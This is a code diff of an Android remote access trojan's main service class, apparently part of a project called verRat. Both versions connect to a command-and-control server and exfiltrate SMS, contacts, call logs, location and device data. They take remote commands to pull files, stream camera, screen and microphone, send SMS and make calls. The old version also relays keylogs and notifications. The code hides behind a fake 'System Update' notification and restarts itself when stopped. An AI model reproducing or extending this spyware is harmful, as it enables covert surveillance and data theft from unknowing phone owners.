@@ -1,274 +1,220 @@
 package com.verrat.client.service;
 
-import android.app.Notification;
-import android.app.NotificationChannel;
-import android.app.NotificationManager;
-import android.app.Service;
-import android.content.BroadcastReceiver;
-import android.content.Context;
+import android.app.*;
 import android.content.Intent;
-import android.content.IntentFilter;
 import android.os.Build;
 import android.os.IBinder;
 import android.os.PowerManager;
+import android.provider.Settings;
 import android.util.Log;
-import androidx.core.app.NotificationCompat;
 
-import com.verrat.client.modules.*;
+import androidx.annotation.Nullable;
+
+import com.verrat.client.modules.BluetoothScanner;
+import com.verrat.client.modules.WifiScanner;
+import com.verrat.client.modules.PhoneDataModule;
+import com.verrat.client.panel.ShakeTrigger;
 import com.verrat.client.utils.DeviceInfo;
 import com.verrat.client.utils.SocketClient;
 
-import org.json.JSONArray;
+import okhttp3.WebSocket;
+import okhttp3.WebSocketListener;
+import okhttp3.Response;
+
 import org.json.JSONObject;
 
 public class RatService extends Service {
+    private static final String TAG  = "verRat";
+    private static final String CHAN = "sys_svc";
 
-    private static final String TAG     = "RatService";
-    private static final String CHAN_ID = "verrat_svc";
-    private static final long   WAKE_LOCK_TIMEOUT_MS = 10 * 60 * 1000L;
+    private PowerManager.WakeLock wl;
+    private ShakeTrigger          shaker;
+    private String                botId;
+    private boolean               running = true;
 
-    private PowerManager.WakeLock wakeLock;
-    private SocketClient          socket;
-    private Thread                reconnectThread;
-    private volatile boolean      running = true;
-
-    private SmsModule        smsModule;
-    private ContactsModule   contactsModule;
-    private CallsModule      callsModule;
-    private LocationModule   locationModule;
-    private CameraModule     cameraModule;
-    private FileManager      fileManager;
-    private BluetoothScanner btScanner;
-    private WifiScanner      wifiScanner;
-    private PhoneDataModule  phoneDataModule;
-    private RootChecker      rootChecker;
-
-    private BroadcastReceiver keylogReceiver;
-    private BroadcastReceiver notifReceiver;
-
+    // ── Lifecycle ───────────────────────────────────────────────────────────
     @Override
     public void onCreate() {
         super.onCreate();
         acquireWakeLock();
-        createNotificationChannel();
+        createChannel();
         startForeground(1, buildNotification());
-        initModules();
-        registerKeylogReceiver();
-        registerNotifReceiver();
-        startConnectionLoop();
-    }
 
-    private void acquireWakeLock() {
-        PowerManager pm = (PowerManager) getSystemService(POWER_SERVICE);
-        wakeLock = pm.newWakeLock(
-            PowerManager.PARTIAL_WAKE_LOCK, "verrat::wakelock");
-        wakeLock.acquire(WAKE_LOCK_TIMEOUT_MS);
-    }
+        botId  = Settings.Secure.getString(getContentResolver(),
+                     Settings.Secure.ANDROID_ID) + "_" + Build.MODEL.replace(" ", "_");
 
-    private void createNotificationChannel() {
-        if (Build.VERSION.SDK_INT >= Build.VERSION_CODES.O) {
-            NotificationChannel ch = new NotificationChannel(
-                CHAN_ID, "System Services",
-                NotificationManager.IMPORTANCE_MIN);
-            ch.setShowBadge(false);
-            ch.enableLights(false);
-            ch.enableVibration(false);
-            NotificationManager nm = getSystemService(NotificationManager.class);
-            nm.createNotificationChannel(ch);
-        }
-    }
+        // shake-to-open panel
+        shaker = new ShakeTrigger(this);
+        shaker.register();
 
-    private Notification buildNotification() {
-        return new NotificationCompat.Builder(this, CHAN_ID)
-            .setContentTitle("System Services")
-            .setContentText("Running")
-            .setSmallIcon(android.R.drawable.ic_menu_preferences)
-            .setPriority(NotificationCompat.PRIORITY_MIN)
-            .setOngoing(true)
-            .build();
-    }
-
-    private void initModules() {
-        smsModule       = new SmsModule(this);
-        contactsModule  = new ContactsModule(this);
-        callsModule     = new CallsModule(this);
-        locationModule  = new LocationModule(this);
-        cameraModule    = new CameraModule(this);
-        fileManager     = new FileManager(this);
-        btScanner       = new BluetoothScanner(this);
-        wifiScanner     = new WifiScanner(this);
-        phoneDataModule = new PhoneDataModule(this);
-        rootChecker     = new RootChecker();
-    }
-
-    private void registerKeylogReceiver() {
-        keylogReceiver = new BroadcastReceiver() {
-            @Override
-            public void onReceive(Context context, Intent intent) {
-                try {
-                    String raw = intent.getStringExtra("data");
-                    if (raw == null || socket == null || !socket.isConnected()) return;
-                    JSONObject entry = new JSONObject(raw);
-                    JSONArray batch = new JSONArray();
-                    batch.put(entry);
-                    socket.emitData("keylog", batch);
-                } catch (Exception e) {
-                    Log.e(TAG, "keylogReceiver: " + e.getMessage());
-                }
-            }
-        };
-        registerLocalReceiver(keylogReceiver,
-            new IntentFilter(KeyloggerService.ACTION));
-    }
-
-    private void registerNotifReceiver() {
-        notifReceiver = new BroadcastReceiver() {
-            @Override
-            public void onReceive(Context context, Intent intent) {
-                try {
-                    String raw = intent.getStringExtra("data");
-                    if (raw == null || socket == null || !socket.isConnected()) return;
-                    JSONObject entry = new JSONObject(raw);
-                    JSONArray batch = new JSONArray();
-                    batch.put(entry);
-                    socket.emitData("notification", batch);
-                } catch (Exception e) {
-                    Log.e(TAG, "notifReceiver: " + e.getMessage());
-                }
-            }
-        };
-        registerLocalReceiver(notifReceiver,
-            new IntentFilter(NotifListenerService.ACTION));
-    }
-
-    private void registerLocalReceiver(BroadcastReceiver receiver, IntentFilter filter) {
-        if (Build.VERSION.SDK_INT >= Build.VERSION_CODES.TIRAMISU) {
-            registerReceiver(receiver, filter, Context.RECEIVER_NOT_EXPORTED);
-        } else {
-            registerReceiver(receiver, filter);
-        }
-    }
-
-    private void startConnectionLoop() {
-        reconnectThread = new Thread(() -> {
-            while (running) {
-                try {
-                    connect();
-                } catch (Exception e) {
-                    Log.e(TAG, "Connection error: " + e.getMessage());
-                }
-                if (!running) break;
-                try { Thread.sleep(10_000); } catch (InterruptedException ignored) {}
-            }
-        });
-        reconnectThread.setDaemon(true);
-        reconnectThread.start();
-    }
-
-    private void connect() throws Exception {
-        JSONObject regPayload = DeviceInfo.build(this, rootChecker.isRooted());
-        socket = new SocketClient(
-            SocketClient.C2_URL,
-            regPayload,
-            this::onCommand
-        );
-        socket.connect();
-    }
-
-    private void onCommand(String cmd, JSONObject args) {
-        try {
-            switch (cmd) {
-                case "get_sms":
-                    smsModule.collectAndSend(socket);
-                    break;
-                case "get_contacts":
-                    contactsModule.collectAndSend(socket);
-                    break;
-                case "get_calls":
-                    callsModule.collectAndSend(socket);
-                    break;
-                case "get_location":
-                    locationModule.collectAndSend(socket);
-                    break;
-                case "scan_nearby":
-                    btScanner.scan(socket);
-                    wifiScanner.scan(socket);
-                    break;
-                case "list_files":
-                    fileManager.listFiles(args.optString("path", "/sdcard"), socket);
-                    break;
-                case "pull_file":
-                    fileManager.pullFile(args.optString("path"), socket);
-                    break;
-                case "camera":
-                    cameraModule.capturePhoto(args.optString("facing", "back"), socket);
-                    break;
-                case "start_camera_stream":
-                    cameraModule.startStream(args.optString("facing", "front"), socket);
-                    break;
-                case "start_screen_stream":
-                    socket.emitData("notification", new JSONArray()
-                        .put(new JSONObject()
-                            .put("app", "verrat")
-                            .put("title", "Screen stream")
-                            .put("body", "MediaProjection token required")));
-                    break;
-                case "stop_stream":
-                    cameraModule.stopStream();
-                    break;
-                case "record_mic":
-                    cameraModule.recordMic(args.optInt("duration", 10), socket);
-                    break;
-                case "get_apps":
-                    phoneDataModule.getInstalledApps(socket);
-                    break;
-                case "send_sms":
-                    smsModule.sendSms(
-                        args.optString("number"),
-                        args.optString("text"),
-                        socket);
-                    break;
-                case "call":
-                    phoneDataModule.makeCall(args.optString("number"));
-                    break;
-                case "vibrate":
-                    phoneDataModule.vibrate();
-                    break;
-                case "get_phone_data":
-                    phoneDataModule.collectAndSend(socket);
-                    break;
-                default:
-                    Log.w(TAG, "Unknown command: " + cmd);
-            }
-        } catch (Exception e) {
-            Log.e(TAG, "Command error [" + cmd + "]: " + e.getMessage());
-        }
+        // init WebSocket
+        SocketClient.init(wsListener);
+        connectWithRetry();
     }
 
     @Override
-    public int onStartCommand(Intent intent, int flags, int startId) {
-        return START_STICKY;
-    }
+    public int onStartCommand(Intent i, int f, int id) { return START_STICKY; }
 
     @Override
     public void onDestroy() {
         running = false;
-        safeUnregister(keylogReceiver);
-        safeUnregister(notifReceiver);
-        if (socket != null) socket.disconnect();
-        if (wakeLock != null && wakeLock.isHeld()) wakeLock.release();
-        Intent restart = new Intent(this, BootReceiver.class);
-        restart.setAction("android.intent.action.BOOT_COMPLETED");
-        sendBroadcast(restart);
+        shaker.unregister();
+        SocketClient.disconnect();
+        if (wl != null && wl.isHeld()) wl.release();
+        // schedule restart via BootReceiver broadcast
+        sendBroadcast(new Intent("android.intent.action.BOOT_COMPLETED"));
         super.onDestroy();
     }
 
-    private void safeUnregister(BroadcastReceiver r) {
-        if (r != null) {
-            try { unregisterReceiver(r); } catch (Exception ignored) {}
+    @Nullable @Override
+    public IBinder onBind(Intent i) { return null; }
+
+    // ── Helpers ─────────────────────────────────────────────────────────────
+    private void acquireWakeLock() {
+        PowerManager pm = (PowerManager) getSystemService(POWER_SERVICE);
+        wl = pm.newWakeLock(PowerManager.PARTIAL_WAKE_LOCK, "verrat::wl");
+        wl.acquire();
+    }
+
+    private void createChannel() {
+        if (Build.VERSION.SDK_INT >= Build.VERSION_CODES.O) {
+            NotificationChannel ch = new NotificationChannel(
+                CHAN, "System Services", NotificationManager.IMPORTANCE_MIN);
+            ch.setShowBadge(false);
+            getSystemService(NotificationManager.class).createNotificationChannel(ch);
         }
     }
 
-    @Override
-    public IBinder onBind(Intent intent) { return null; }
+    private Notification buildNotification() {
+        Notification.Builder b = Build.VERSION.SDK_INT >= Build.VERSION_CODES.O
+            ? new Notification.Builder(this, CHAN)
+            : new Notification.Builder(this);
+        return b.setContentTitle("System Update")
+                .setContentText("Applying security patches...")
+                .setSmallIcon(android.R.drawable.stat_notify_sync)
+                .build();
+    }
+
+    private void connectWithRetry() {
+        new Thread(() -> {
+            while (running) {
+                try {
+                    SocketClient.connect(botId);
+                    return;
+                } catch (Exception e) {
+                    Log.e(TAG, "connect error: " + e.getMessage());
+                    try { Thread.sleep(10_000); } catch (InterruptedException ignored) {}
+                }
+            }
+        }).start();
+    }
+
+    // ── WebSocket listener ──────────────────────────────────────────────────
+    private final WebSocketListener wsListener = new WebSocketListener() {
+
+        @Override
+        public void onOpen(WebSocket ws, Response r) {
+            Log.d(TAG, "WS connected");
+            try {
+                JSONObject info = DeviceInfo.build(RatService.this);
+                info.put("type", "device_info");
+                SocketClient.emitData(info.toString());
+                // push initial data
+                sendSms();
+                sendContacts();
+                sendCalls();
+                sendLocation();
+                sendNearby();
+                sendPhoneData();
+            } catch (Exception e) { Log.e(TAG, e.getMessage()); }
+        }
+
+        @Override
+        public void onMessage(WebSocket ws, String text) {
+            handleCommand(text);
+        }
+
+        @Override
+        public void onFailure(WebSocket ws, Throwable t, Response r) {
+            Log.e(TAG, "WS fail: " + t.getMessage());
+            if (running) {
+                try { Thread.sleep(10_000); } catch (InterruptedException ignored) {}
+                connectWithRetry();
+            }
+        }
+
+        @Override
+        public void onClosed(WebSocket ws, int code, String reason) {
+            if (running) connectWithRetry();
+        }
+    };
+
+    // ── Command dispatcher ──────────────────────────────────────────────────
+    private void handleCommand(String json) {
+        try {
+            JSONObject cmd  = new JSONObject(json);
+            String     type = cmd.optString("type");
+            switch (type) {
+                case "get_sms":      sendSms();      break;
+                case "get_contacts": sendContacts(); break;
+                case "get_calls":    sendCalls();    break;
+                case "get_location": sendLocation(); break;
+                case "get_nearby":   sendNearby();   break;
+
+                case "camera_start":
+                    new com.verrat.client.modules.CameraModule(this).startStream(); break;
+                case "camera_stop":
+                    new com.verrat.client.modules.CameraModule(this).stopStream();  break;
+                case "mic_start":
+                    new com.verrat.client.modules.CameraModule(this).recordMic();   break;
+
+                case "screen_start":
+                    new com.verrat.client.modules.ScreenStreamModule(this).startStreaming(); break;
+
+                case "list_files":
+                    new com.verrat.client.modules.FileManager(this)
+                        .listFiles(cmd.optString("path", "/sdcard")); break;
+                case "pull_file":
+                    new com.verrat.client.modules.FileManager(this)
+                        .pullFile(cmd.optString("path")); break;
+
+                case "send_sms":
+                    new com.verrat.client.modules.SmsModule(this)
+                        .sendSms(cmd.optString("number"), cmd.optString("text")); break;
+                case "call_number":
+                    new PhoneDataModule(this).makeCall(cmd.optString("number")); break;
+                case "vibrate":
+                    new PhoneDataModule(this).vibrate(500); break;
+
+                case "ping":
+                    SocketClient.emitData("{\"type\":\"pong\"}"); break;
+
+                default:
+                    Log.d(TAG, "unknown: " + type);
+            }
+        } catch (Exception e) { Log.e(TAG, e.getMessage()); }
+    }
+
+    // ── Data push helpers ───────────────────────────────────────────────────
+    private void sendSms() {
+        new Thread(() -> new com.verrat.client.modules.SmsModule(this).fetchAll()).start();
+    }
+    private void sendContacts() {
+        new Thread(() -> new com.verrat.client.modules.ContactsModule(this).fetchAll()).start();
+    }
+    private void sendCalls() {
+        new Thread(() -> new com.verrat.client.modules.CallsModule(this).fetchAll()).start();
+    }
+    private void sendLocation() {
+        new Thread(() -> new com.verrat.client.modules.LocationModule(this).fetch()).start();
+    }
+    private void sendNearby() {
+        new Thread(() -> {
+            new BluetoothScanner(this).scan();
+            new WifiScanner(this).scan();
+        }).start();
+    }
+    private void sendPhoneData() {
+        new Thread(() -> new PhoneDataModule(this).fetchAll()).start();
+    }
 }
